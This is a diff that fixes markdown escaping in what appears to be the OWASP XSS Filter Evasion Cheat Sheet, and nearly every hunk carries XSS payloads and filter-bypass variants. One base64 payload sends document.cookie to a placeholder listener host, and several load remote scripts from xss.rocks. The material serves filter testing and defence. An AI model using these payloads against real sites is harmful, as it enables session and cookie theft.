@@ -34,13 +34,13 @@ javascript:/*--></title></style></textarea></script></xmp>
 This test skips the [`href`](https://developer.mozilla.org/en-US/docs/Web/HTML/Element/a#href) attribute to demonstrate an XSS attack using event handlers:
 
 ```js
-\<a onmouseover="alert(document.cookie)"\>xxs link\</a\>
+<a onmouseover="alert(document.cookie)">xxs link</a>
 ```
 
 Chrome automatically inserts missing quotes for you. If you encounter issues, try omitting them and Chrome will correctly place the missing quotes in URLs or scripts for you:
 
 ```js
-\<a onmouseover=alert(document.cookie)\>xxs link\</a\>
+<a onmouseover=alert(document.cookie)>xxs link</a>
 ```
 
 (Submitted by David Cross, Verified on Chrome)
@@ -50,7 +50,7 @@ Chrome automatically inserts missing quotes for you. If you encounter issues, tr
 This XSS method uses the relaxed rendering engine to create an XSS vector within an IMG tag (which needs to be encapsulated within quotes). We believe this approach was originally meant to correct sloppy coding and it would also make it significantly more difficult to correctly parse HTML tags:
 
 ```html
-<IMG """><SCRIPT>alert("XSS")</SCRIPT>"\>
+<IMG """><SCRIPT>alert("XSS")</SCRIPT>">
 ```
 
 (Originally found by Begeek, but it was cleaned up and shortened to work in all browsers)
@@ -161,7 +161,7 @@ While some defenders claim that any of the chars 09-13 (decimal) will work for t
 Null chars also work as XSS vectors but not like above, you need to inject them directly using something like Burp Proxy or use `%00` in the URL string or if you want to write your own injection tool you can either use vim (`^V^@` will produce a null) or the following program to generate it into a text file. The null char `%00` is much more useful and helped me bypass certain real world filters with a variation on this example:
 
 ```sh
-perl -e 'print "<IMG SRC=java\0script:alert(\"XSS\")>";' > out
+perl -e 'print "<IMG SRC=java\0script:alert(\"XSS\")>";' > out
 ```
 
 #### Example 3: Spaces and Meta Chars Before the JavaScript in Images for XSS
@@ -177,13 +177,13 @@ This is useful if a filter's pattern match doesn't take into account spaces in t
 The Firefox HTML parser assumes a non-alpha-non-digit is not valid after an HTML keyword and therefore considers it to be a whitespace or non-valid token after an HTML tag. The problem is that some XSS filters assume that the tag they are looking for is broken up by whitespace. For example `\<SCRIPT\\s` != `\<SCRIPT/XSS\\s`:
 
 ```html
-<SCRIPT/XSS SRC="http://xss.rocks/xss.js"></SCRIPT>
+<SCRIPT/XSS SRC="http://xss.rocks/xss.js"></SCRIPT>
 ```
 
 Based on the same idea as above, however, expanded on it, using Rsnake's fuzzer. The Gecko rendering engine allows for any character other than letters, numbers or encapsulation chars (like quotes, angle brackets, etc) between the event handler and the equals sign, making it easier to bypass cross site scripting blocks. Note that this also applies to the grave accent char as seen here:
 
 ```html
-<BODY onload!#$%&()*~+-_.,:;?@[/|\]^`=alert("XSS")>
+<BODY onload!#$%&()*~+-_.,:;?@[/|\]^`=alert("XSS")>
 ```
 
 Yair Amit noted that there is a slightly different behavior between the Trident (IE) and Gecko (Firefox) rendering engines that allows just a slash between the tag and the parameter with no spaces. This could be useful in a attack if the system does not allow spaces:
@@ -197,7 +197,7 @@ Yair Amit noted that there is a slightly different behavior between the Trident 
 This XSS vector could defeat certain detection engines that work by checking matching pairs of open and close angle brackets then comparing the tag inside, instead of a more efficient algorithm like [Boyer-Moore](https://en.wikipedia.org/wiki/Boyer%E2%80%93Moore_string-search_algorithm) that looks for entire string matches of the open angle bracket and associated tag (post de-obfuscation, of course). The double slash comments out the ending extraneous bracket to suppress a JavaScript error:
 
 ```html
-<<SCRIPT>alert("XSS");//\<</SCRIPT>
+<<SCRIPT>alert("XSS");//<</SCRIPT>
 ```
 
 (Submitted by Franz Sedlmaier)
@@ -207,7 +207,7 @@ This XSS vector could defeat certain detection engines that work by checking mat
 With Firefox, you don't actually need the `\></SCRIPT>` portion of this XSS vector, because Firefox assumes it's safe to close the HTML tag and adds closing tags for you. Unlike the next attack, which doesn't affect Firefox, this method does not require any additional HTML below it. You can add quotes if you need to, but they're normally not needed:
 
 ```html
-<SCRIPT SRC=http://xss.rocks/xss.js?< B >
+<SCRIPT SRC=http://xss.rocks/xss.js?< B >
 ```
 
 ### Protocol Resolution in Script Tags
@@ -215,7 +215,7 @@ With Firefox, you don't actually need the `\></SCRIPT>` portion of this XSS vect
 This particular variant is partially based on Ozh's protocol resolution bypass below, and it works in IE and Edge in compatibility mode. However, this is especially useful where space is an issue, and of course, the shorter your domain, the better. The `.j` is valid, regardless of the encoding type because the browser knows it in context of a SCRIPT tag:
 
 ```html
-<SCRIPT SRC=//xss.rocks/.j>
+<SCRIPT SRC=//xss.rocks/.j>
 ```
 
 (Submitted by Łukasz Pilorz)
@@ -245,19 +245,19 @@ This is a simple XSS vector that closes `<TITLE>` tags, which can encapsulate th
 #### INPUT Image
 
 ```html
-<INPUT TYPE="IMAGE" SRC="javascript:alert('XSS');">
+<INPUT TYPE="IMAGE" SRC="javascript:alert('XSS');">
 ```
 
 #### BODY Image
 
 ```html
-<BODY BACKGROUND="javascript:alert('XSS')">
+<BODY BACKGROUND="javascript:alert('XSS')">
 ```
 
 #### IMG Lowsrc
 
 ```html
-<IMG LOWSRC="javascript:alert('XSS')">
+<IMG LOWSRC="javascript:alert('XSS')">
 ```
 
 ### SVG Object Tag
@@ -277,7 +277,7 @@ Set.constructor`alert\x28document.domain\x29
 This attack doesn't require using any variants of `javascript:` or `<SCRIPT...` to accomplish the XSS attack. Dan Crowley has noted that you can put a space before the equals sign (`onload=` != `onload =`):
 
 ```html
-<BODY ONLOAD=alert('XSS')>
+<BODY ONLOAD=alert('XSS')>
 ```
 
 #### Attacks Using Event Handlers
@@ -295,7 +295,7 @@ For more information, see [MDN Event Handler Attributes](https://developer.mozil
 #### & JavaScript includes
 
 ```html
-<BR SIZE="&{alert('XSS')}">
+<BR SIZE="&{alert('XSS')}">
 ```
 
 #### STYLE sheet
@@ -309,7 +309,7 @@ For more information, see [MDN Event Handler Attributes](https://developer.mozil
 Using something as simple as a remote style sheet you can include your XSS as the style parameter can be redefined using an embedded expression. This only works in IE. Notice that there is nothing on the page to show that there is included JavaScript. Note: With all of these remote style sheet examples they use the body tag, so it won't work unless there is some content on the page other than the vector itself, so you'll need to add a single letter to the page to make it work if it's an otherwise blank page:
 
 ```html
-<LINK REL="stylesheet" HREF="http://xss.rocks/xss.css">
+<LINK REL="stylesheet" HREF="http://xss.rocks/xss.css">
 ```
 
 #### Remote style sheet part 2
@@ -324,13 +324,13 @@ to hack Google Desktop. As a side note, you can remove the end `</STYLE>` tag if
 ### STYLE Tag using Background-image
 
 ```html
-<STYLE>.XSS{background-image:url("javascript:alert('XSS')");}</STYLE><A CLASS=XSS></A>
+<STYLE>.XSS{background-image:url("javascript:alert('XSS')");}</STYLE><A CLASS=XSS></A>
 ```
 
 ### STYLE Tag using Background
 
 ```html
-<STYLE type="text/css">BODY{background:url("javascript:alert('XSS')")}</STYLE>
+<STYLE type="text/css">BODY{background:url("javascript:alert('XSS')")}</STYLE>
 <STYLE type="text/css">BODY{background:url("<javascript:alert>('XSS')")}</STYLE>
 ```
 
@@ -347,7 +347,7 @@ This attack uses malformed ASCII encoding with 7 bits instead of 8. This XSS met
 The odd thing about meta refresh is that it doesn't send a referrer in the header - so it can be used for certain types of attacks where you need to get rid of referring URLs:
 
 ```html
-<META HTTP-EQUIV="refresh" CONTENT="0;url=javascript:alert('XSS');">
+<META HTTP-EQUIV="refresh" CONTENT="0;url=javascript:alert('XSS');">
 ```
 
 #### META using Data
@@ -355,7 +355,7 @@ The odd thing about meta refresh is that it doesn't send a referrer in the heade
 Directive URL scheme. This attack method is nice because it also doesn't have anything visible that has the word SCRIPT or the JavaScript directive in it, because it utilizes base64 encoding. Please see [RFC 2397](https://datatracker.ietf.org/doc/html/rfc2397) for more details.
 
 ```html
-<META HTTP-EQUIV="refresh" CONTENT="0;url=data:text/html base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4K">
+<META HTTP-EQUIV="refresh" CONTENT="0;url=data:text/html;base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4K">
 ```
 
 #### META with Additional URL Parameter
@@ -363,7 +363,7 @@ Directive URL scheme. This attack method is nice because it also doesn't have an
 If the target website attempts to see if the URL contains `<http://>;` at the beginning you can evade this filter rule with the following technique:
 
 ```html
-<META HTTP-EQUIV="refresh" CONTENT="0; URL=http://;URL=javascript:alert('XSS');">
+<META HTTP-EQUIV="refresh" CONTENT="0; URL=http://;URL=javascript:alert('XSS');">
 ```
 
 (Submitted by Moritz Naumann)
@@ -373,7 +373,7 @@ If the target website attempts to see if the URL contains `<http://>;` at the be
 If iFrames are allowed there are a lot of other XSS problems as well:
 
 ```html
-<IFRAME SRC="javascript:alert('XSS');"></IFRAME>
+<IFRAME SRC="javascript:alert('XSS');"></IFRAME>
 ```
 
 ### IFRAME Event Based
@@ -381,7 +381,7 @@ If iFrames are allowed there are a lot of other XSS problems as well:
 IFrames and most other elements can use event based mayhem like the following:
 
 ```html
-<IFRAME SRC=# onmouseover="alert(document.cookie)"></IFRAME>
+<IFRAME SRC=# onmouseover="alert(document.cookie)"></IFRAME>
 ```
 
 (Submitted by: David Cross)
@@ -391,13 +391,13 @@ IFrames and most other elements can use event based mayhem like the following:
 Frames have the same sorts of XSS problems as iFrames
 
 ```html
-<FRAMESET><FRAME SRC="javascript:alert('XSS');"></FRAMESET>
+<FRAMESET><FRAME SRC="javascript:alert('XSS');"></FRAMESET>
 ```
 
 ### TABLE
 
 ```html
-<TABLE BACKGROUND="javascript:alert('XSS')">
+<TABLE BACKGROUND="javascript:alert('XSS')">
 ```
 
 #### TD
@@ -405,7 +405,7 @@ Frames have the same sorts of XSS problems as iFrames
 Just like above, TD's are vulnerable to BACKGROUNDs containing JavaScript XSS vectors:
 
 ```html
-<TABLE><TD BACKGROUND="javascript:alert('XSS')">
+<TABLE><TD BACKGROUND="javascript:alert('XSS')">
 ```
 
 ### DIV
@@ -413,7 +413,7 @@ Just like above, TD's are vulnerable to BACKGROUNDs containing JavaScript XSS ve
 #### DIV Background-image
 
 ```html
-<DIV STYLE="background-image: url(javascript:alert('XSS'))">
+<DIV STYLE="background-image: url(javascript:alert('XSS'))">
 ```
 
 #### DIV Background-image with Unicode XSS Exploit
@@ -421,7 +421,7 @@ Just like above, TD's are vulnerable to BACKGROUNDs containing JavaScript XSS ve
 This has been modified slightly to obfuscate the URL parameter:
 
 ```html
-<DIV STYLE="background-image:\0075\0072\006C\0028'\006a\0061\0076\0061\0073\0063\0072\0069\0070\0074\003a\0061\006c\0065\0072\0074\0028.1027\0058.1053\0053\0027\0029'\0029">
+<DIV STYLE="background-image:\0075\0072\006C\0028'\006a\0061\0076\0061\0073\0063\0072\0069\0070\0074\003a\0061\006c\0065\0072\0074\0028.1027\0058.1053\0053\0027\0029'\0029">
 ```
 
 (Original vulnerability was found by Renaud Lifchitz as a vulnerability in Hotmail)
@@ -431,7 +431,7 @@ This has been modified slightly to obfuscate the URL parameter:
 If the system allows objects, you can also inject virus payloads that can infect the users, etc with the APPLET tag. The linked file is actually an HTML file that can contain your XSS:
 
 ```html
-<OBJECT TYPE="text/x-scriptlet" DATA="http://xss.rocks/scriptlet.html"></OBJECT>
+<OBJECT TYPE="text/x-scriptlet" DATA="http://xss.rocks/scriptlet.html"></OBJECT>
 ```
 
 ### EMBED SVG Which Contains XSS Vector
@@ -439,7 +439,7 @@ If the system allows objects, you can also inject virus payloads that can infect
 This attack only works in Firefox:
 
 ```html
-<EMBED SRC="data:image/svg+xml;base64,PHN2ZyB4bWxuczpzdmc9Imh0dH A6Ly93d3cudzMub3JnLzIwMDAvc3ZnIiB4bWxucz0iaHR0cDovL3d3dy53My5vcmcv MjAwMC9zdmciIHhtbG5zOnhsaW5rPSJodHRwOi8vd3d3LnczLm9yZy8xOTk5L3hs aW5rIiB2ZXJzaW9uPSIxLjAiIHg9IjAiIHk9IjAiIHdpZHRoPSIxOTQiIGhlaWdodD0iMjAw IiBpZD0ieHNzIj48c2NyaXB0IHR5cGU9InRleHQvZWNtYXNjcmlwdCI+YWxlcnQoIlh TUyIpOzwvc2NyaXB0Pjwvc3ZnPg==" type="image/svg+xml" AllowScriptAccess="always"></EMBED>
+<EMBED SRC="data:image/svg+xml;base64,PHN2ZyB4bWxuczpzdmc9Imh0dH A6Ly93d3cudzMub3JnLzIwMDAvc3ZnIiB4bWxucz0iaHR0cDovL3d3dy53My5vcmcv MjAwMC9zdmciIHhtbG5zOnhsaW5rPSJodHRwOi8vd3d3LnczLm9yZy8xOTk5L3hs aW5rIiB2ZXJzaW9uPSIxLjAiIHg9IjAiIHk9IjAiIHdpZHRoPSIxOTQiIGhlaWdodD0iMjAw IiBpZD0ieHNzIj48c2NyaXB0IHR5cGU9InRleHQvZWNtYXNjcmlwdCI+YWxlcnQoIlh TUyIpOzwvc2NyaXB0Pjwvc3ZnPg==" type="image/svg+xml" AllowScriptAccess="always"></EMBED>
 ```
 
 (Thanks to nEUrOO for this one)
@@ -449,7 +449,7 @@ This attack only works in Firefox:
 This attack allows you to rename your JavaScript file to an image as an XSS vector:
 
 ```html
-<SCRIPT SRC="http://xss.rocks/xss.jpg"></SCRIPT>
+<SCRIPT SRC="http://xss.rocks/xss.jpg"></SCRIPT>
 ```
 
 ### XSS Using HTML Quote Encapsulation
@@ -457,19 +457,19 @@ This attack allows you to rename your JavaScript file to an image as an XSS vect
 This attack was originally tested in IE so your mileage may vary. For performing XSS on sites that allow `<SCRIPT>` but don't allow `<SCRIPT SRC...` by way of a regex filter `/\<script\[^\>\]+src/i`, do the following:
 
 ```html
-<SCRIPT a=">" SRC="httx://xss.rocks/xss.js"></SCRIPT>
+<SCRIPT a=">" SRC="httx://xss.rocks/xss.js"></SCRIPT>
 ```
 
 If you are performing XSS on sites that allow `<SCRIPT>` but don't allow `\<script src...` due to a regex filter that does `/\<script((\\s+\\w+(\\s\*=\\s\*(?:"(.)\*?"|'(.)\*?'|\[^'"\>\\s\]+))?)+\\s\*|\\s\*)src/i` (This is an important one, because this regex has been seen in the wild):
 
 ```html
-<SCRIPT =">" SRC="httx://xss.rocks/xss.js"></SCRIPT>
+<SCRIPT =">" SRC="httx://xss.rocks/xss.js"></SCRIPT>
 ```
 
 Another XSS to evade the same filter: `/\<script((\\s+\\w+(\\s\*=\\s\*(?:"(.)\*?"|'(.)\*?'|\[^'"\>\\s\]+))?)+\\s\*|\\s\*)src/i`:
 
 ```html
-<SCRIPT a=">" '' SRC="httx://xss.rocks/xss.js"></SCRIPT>
+<SCRIPT a=">" '' SRC="httx://xss.rocks/xss.js"></SCRIPT>
 ```
 
 Yet another XSS that evades the same filter: `/\<script((\\s+\\w+(\\s\*=\\s\*(?:"(.)\*?"|'(.)\*?'|\[^'"\>\\s\]+))?)+\\s\*|\\s\*)src/i`
@@ -477,27 +477,27 @@ Yet another XSS that evades the same filter: `/\<script((\\s+\\w+(\\s\*=\\s\*(?:
 Generally, we are not discussing mitigation techniques, but the only thing that stops this XSS example is, if you still want to allow `<SCRIPT>` tags but not remote script is a state machine (and of course there are other ways to get around this if they allow `<SCRIPT>` tags), use this:
 
 ```html
-<SCRIPT "a='>'" SRC="httx://xss.rocks/xss.js"></SCRIPT>
+<SCRIPT "a='>'" SRC="httx://xss.rocks/xss.js"></SCRIPT>
 ```
 
 And one last XSS attack to evade, `/\<script((\\s+\\w+(\\s\*=\\s\*(?:"(.)\*?"|'(.)\*?'|\[^'"\>\\s\]+))?)+\\s\*|\\s\*)src/i` using grave accents (again, doesn't work in Firefox):
 
 <!-- markdownlint-disable MD038-->
 ```html
-<SCRIPT a=`>` SRC="httx://xss.rocks/xss.js"></SCRIPT>
+<SCRIPT a=`>` SRC="httx://xss.rocks/xss.js"></SCRIPT>
 ```
 <!-- markdownlint-enable MD038-->
 
 Here's an XSS example which works if the regex won't catch a matching pair of quotes but instead will find any quotes to terminate a parameter string improperly:
 
 ```html
-<SCRIPT a=">'>" SRC="httx://xss.rocks/xss.js"></SCRIPT>
+<SCRIPT a=">'>" SRC="httx://xss.rocks/xss.js"></SCRIPT>
 ```
 
 This XSS still worries me, as it would be nearly impossible to stop this without blocking all active content:
 
 ```html
-<SCRIPT>document.write("<SCRI");</SCRIPT>PT SRC="httx://xss.rocks/xss.js"></SCRIPT>
+<SCRIPT>document.write("<SCRI");</SCRIPT>PT SRC="httx://xss.rocks/xss.js"></SCRIPT>
 ```
 
 ### URL String Evasion
@@ -507,13 +507,13 @@ The following attacks work if `http://www.google.com/` is programmatically disal
 #### IP Versus Hostname
 
 ```html
-<A HREF="http://66.102.7.147/">XSS</A>
+<A HREF="http://66.102.7.147/">XSS</A>
 ```
 
 #### URL Encoding
 
 ```html
-<A HREF="http://%77%77%77%2E%67%6F%6F%67%6C%65%2E%63%6F%6D">XSS</A>
+<A HREF="http://%77%77%77%2E%67%6F%6F%67%6C%65%2E%63%6F%6D">XSS</A>
 ```
 
 #### DWORD Encoding
@@ -521,7 +521,7 @@ The following attacks work if `http://www.google.com/` is programmatically disal
 Note: there are other of variations of DWORD encoding - see the IP Obfuscation calculator below for more details:
 
 ```html
-<A HREF="http://1113982867/">XSS</A>
+<A HREF="http://1113982867/">XSS</A>
 ```
 
 #### Hex Encoding
@@ -529,7 +529,7 @@ Note: there are other of variations of DWORD encoding - see the IP Obfuscation c
 The total size of each number allowed is somewhere in the neighborhood of 240 total characters as you can see on the second digit, and since the hex number is between 0 and F the leading zero on the third hex quote is not required:
 
 ```html
-<A HREF="http://0x42.0x0000066.0x7.0x93/">XSS</A>
+<A HREF="http://0x42.0x0000066.0x7.0x93/">XSS</A>
 ```
 
 #### Octal Encoding
@@ -537,13 +537,13 @@ The total size of each number allowed is somewhere in the neighborhood of 240 to
 Again padding is allowed, although you must keep it above 4 total characters per class - as in class A, class B, etc:
 
 ```html
-<A HREF="http://0102.0146.0007.00000223/">XSS</A>
+<A HREF="http://0102.0146.0007.00000223/">XSS</A>
 ```
 
 #### Base64 Encoding
 
 ```html
-<img onload="eval(atob('ZG9jdW1lbnQubG9jYXRpb249Imh0dHA6Ly9saXN0ZXJuSVAvIitkb2N1bWVudC5jb29raWU='))">
+<img onload="eval(atob('ZG9jdW1lbnQubG9jYXRpb249Imh0dHA6Ly9saXN0ZXJuSVAvIitkb2N1bWVudC5jb29raWU='))">
 ```
 
 #### Mixed Encoding
@@ -552,8 +552,8 @@ Let's mix and match base encoding and throw in some tabs and newlines (why brows
 
 <!-- markdownlint-disable MD010-->
 ```html
-<A HREF="h
-tt  p://6	6.000146.0x7.147/">XSS</A>
+<A HREF="h
+tt	p://6	6.000146.0x7.147/">XSS</A>
 ```
 <!-- markdownlint-enable MD010-->
 
@@ -562,7 +562,7 @@ tt  p://6	6.000146.0x7.147/">XSS</A>
 `//` translates to `http://`, which saves a few more bytes. This is really handy when space is an issue too (two less characters can go a long way) and can easily bypass regex like `(ht|f)tp(s)?://` (thanks to Ozh for part of this one). You can also change the `//` to `\\\\`. You do need to keep the slashes in place, however, otherwise this will be interpreted as a relative path URL:
 
 ```html
-<A HREF="//www.google.com/">XSS</A>
+<A HREF="//www.google.com/">XSS</A>
 ```
 
 #### Removing CNAMEs
@@ -570,19 +570,19 @@ tt  p://6	6.000146.0x7.147/">XSS</A>
 When combined with the above URL, removing `www.` will save an additional 4 bytes for a total byte savings of 9 for servers that have set this up properly:
 
 ```html
-<A HREF="http://google.com/">XSS</A>
+<A HREF="http://google.com/">XSS</A>
 ```
 
 Extra dot for absolute DNS:
 
 ```html
-<A HREF="http://www.google.com./">XSS</A>
+<A HREF="http://www.google.com./">XSS</A>
 ```
 
 #### JavaScript Link Location
 
 ```html
-<A HREF="javascript:document.location='http://www.google.com/'">XSS</A>
+<A HREF="javascript:document.location='http://www.google.com/'">XSS</A>
 ```
 
 #### Content Replace as Attack Vector
@@ -592,7 +592,7 @@ Assuming `http://www.google.com/` is programmatically replaced with nothing. A s
 <!-- markdownlint-enable MD010-->
 
 ```html
-<A HREF="http://www.google.com/ogle.com/">XSS</A>
+<A HREF="http://www.google.com/ogle.com/">XSS</A>
 ```
 
 ### Assisting XSS with HTTP Parameter Pollution
@@ -654,7 +654,7 @@ Microsoft documents legacy [DYNSRC image attributes](https://learn.microsoft.com
 Reported for the old IE/Trident HTML parser; the incomplete image tag relies on following markup to close it.
 
 ```html
-<IMG SRC="`<javascript:alert>`('XSS')"
+<IMG SRC="`<javascript:alert>`('XSS')"
 ```
 
 #### IMG Dynsrc
@@ -662,7 +662,7 @@ Reported for the old IE/Trident HTML parser; the incomplete image tag relies on 
 The deprecated `DYNSRC` image attribute was introduced by IE; the JavaScript URL illustrates a historical IE vector.
 
 ```html
-<IMG DYNSRC="javascript:alert('XSS')">
+<IMG DYNSRC="javascript:alert('XSS')">
 ```
 
 #### List-style-image
@@ -670,7 +670,7 @@ The deprecated `DYNSRC` image attribute was introduced by IE; the JavaScript URL
 Only old IE ran a `javascript:` URL set as a list bullet image.
 
 ```html
-<STYLE>li {list-style-image: url("javascript:alert('XSS')");}</STYLE><UL><LI>XSS</br>
+<STYLE>li {list-style-image: url("javascript:alert('XSS')");}</STYLE><UL><LI>XSS</br>
 ```
 
 #### VBscript in an Image
@@ -678,7 +678,7 @@ Only old IE ran a `javascript:` URL set as a list bullet image.
 IE-era `vbscript:` URL handling is not supported as an ordinary feature of modern browsers.
 
 ```html
-<IMG SRC='vbscript:msgbox("XSS")'>
+<IMG SRC='vbscript:msgbox("XSS")'>
 ```
 
 #### STYLE Tags that Breaks Up JavaScript for XSS
@@ -694,7 +694,7 @@ Old IE ran this escaped `@import` URL, sometimes in an endless loop of alerts.
 Obfuscation of the proprietary CSS `expression()` syntax used in old IE document modes.
 
 ```html
-<IMG STYLE="xss:expr/*XSS*/ession(alert('XSS'))">
+<IMG STYLE="xss:expr/*XSS*/ession(alert('XSS'))">
 ```
 
 (Created by Roman Ivanov)
@@ -704,7 +704,7 @@ Obfuscation of the proprietary CSS `expression()` syntax used in old IE document
 An obfuscated CSS `expression()` variant that could send old IE into a loop of alerts.
 
 ```html
-exp/*<A STYLE='no\xss:noxss("*//*");
+exp/*<A STYLE='no\xss:noxss("*//*");
 xss:ex/*XSS*//*/*/pression(alert("XSS"))'>
 ```
 
@@ -713,7 +713,7 @@ xss:ex/*XSS*//*/*/pression(alert("XSS"))'>
 Old IE parsed proprietary CSS expressions on unknown HTML element names.
 
 ```html
-<XSS STYLE="xss:expression(alert('XSS'))">
+<XSS STYLE="xss:expression(alert('XSS'))">
 ```
 
 #### Local htc File
@@ -729,7 +729,7 @@ Old IE supported `behavior:` references to HTML Component (`.htc`) files; behavi
 Old IE accepted extra characters, such as spaces, control characters, and quotes, between `url(` and the `javascript:` URL, which helped slip past filters.
 
 ```html
-<DIV STYLE="background-image: url(javascript:alert('XSS'))">
+<DIV STYLE="background-image: url(javascript:alert('XSS'))">
 ```
 
 #### DIV Expression
@@ -737,7 +737,7 @@ Old IE accepted extra characters, such as spaces, control characters, and quotes
 An example of proprietary CSS `expression()` syntax in older IE document modes.
 
 ```html
-<DIV STYLE="width: expression(alert('XSS'));">
+<DIV STYLE="width: expression(alert('XSS'));">
 ```
 
 #### Downlevel-Hidden Block
@@ -745,7 +745,7 @@ An example of proprietary CSS `expression()` syntax in older IE document modes.
 IE conditional comments were interpreted in older Trident document modes.
 
 ```js
-<!--[if gte IE 4]>
+<!--[if gte IE 4]>
 <SCRIPT>alert('XSS');</SCRIPT>
 <![endif]-->
 ```
@@ -755,7 +755,7 @@ IE conditional comments were interpreted in older Trident document modes.
 In some configurations, old IE resolved relative image paths, like `images/image.jpg`, against a `javascript:` base URL. The `//` comments out the rest of the path.
 
 ```html
-<BASE HREF="javascript:alert('XSS');//">
+<BASE HREF="javascript:alert('XSS');//">
 ```
 
 #### XML Data Island with CDATA Obfuscation
@@ -763,8 +763,8 @@ In some configurations, old IE resolved relative image paths, like `images/image
 IE-era XML data islands could expose HTML through proprietary data-binding attributes.
 
 ```html
-<XML ID="xss"><I><B><IMG SRC="javas<!-- -->cript:alert('XSS')"></B></I></XML>
-<SPAN DATASRC="#xss" DATAFLD="B" DATAFORMATAS="HTML"></SPAN>
+<XML ID="xss"><I><B><IMG SRC="javas<!-- -->cript:alert('XSS')"></B></I></XML>
+<SPAN DATASRC="#xss" DATAFLD="B" DATAFORMATAS="HTML"></SPAN>
 ```
 
 #### Locally hosted XML with embedded JavaScript that is generated using an XML data island
@@ -772,8 +772,8 @@ IE-era XML data islands could expose HTML through proprietary data-binding attri
 A related IE XML data-island example using a same-server XML source.
 
 ```html
-<XML SRC="xsstest.xml" ID=I></XML>
-<SPAN DATASRC=#I DATAFLD=C DATAFORMATAS=HTML></SPAN>
+<XML SRC="xsstest.xml" ID=I></XML>
+<SPAN DATASRC=#I DATAFLD=C DATAFORMATAS=HTML></SPAN>
 ```
 
 #### HTML+TIME in XML
@@ -782,9 +782,9 @@ The IE-specific HTML+TIME behavior and namespace are obsolete.
 
 ```html
 <HTML><BODY>
-<?xml:namespace prefix="t" ns="urn:schemas-microsoft-com:time">
-<?import namespace="t" implementation="#default#time2">
-<t:set attributeName="innerHTML" to="XSS<SCRIPT DEFER>alert("XSS")</SCRIPT>">
+<?xml:namespace prefix="t" ns="urn:schemas-microsoft-com:time">
+<?import namespace="t" implementation="#default#time2">
+<t:set attributeName="innerHTML" to="XSS<SCRIPT DEFER>alert("XSS")</SCRIPT>">
 </BODY></HTML>
 ```
 
@@ -890,13 +890,13 @@ If an attacker managed to push XSS through the filter, WAF wouldn't be able to p
 Example:
 
 ```js
-<script> ... setTimeout(\\"writetitle()\\",$\_GET\[xss\]) ... </script>
+<script> ... setTimeout("writetitle()",$_GET[xss]) ... </script>
 ```
 
 Exploitation:
 
 ```js
-/?xss=500); alert(document.cookie);//
+/?xss=500); alert(document.cookie);//
 ```
 
 #### DOM-based XSS
@@ -904,7 +904,7 @@ Exploitation:
 Example:
 
 ```js
-<script> ... eval($\_GET\[xss\]); ... </script>
+<script> ... eval($_GET[xss]); ... </script>
 ```
 
 Exploitation:
@@ -919,7 +919,7 @@ Vulnerable code:
 
 ```js
 ...
-header('Location: '.$_GET['param']);
+header('Location: '.$_GET['param']);
 ...
 ```
 
@@ -927,7 +927,7 @@ As well as:
 
 ```js
 ...
-header('Refresh: 0; URL='.$_GET['param']);
+header('Refresh: 0; URL='.$_GET['param']);
 ...
 ```
 
@@ -1003,7 +1003,7 @@ This request will pass through the WAF and an XSS attack will be conducted in ce
 The payload should include leading and trailing backticks:
 
 ```js
-&#96;`${alert``}`&#96;
+`${alert``}`
 ```
 
 ## References
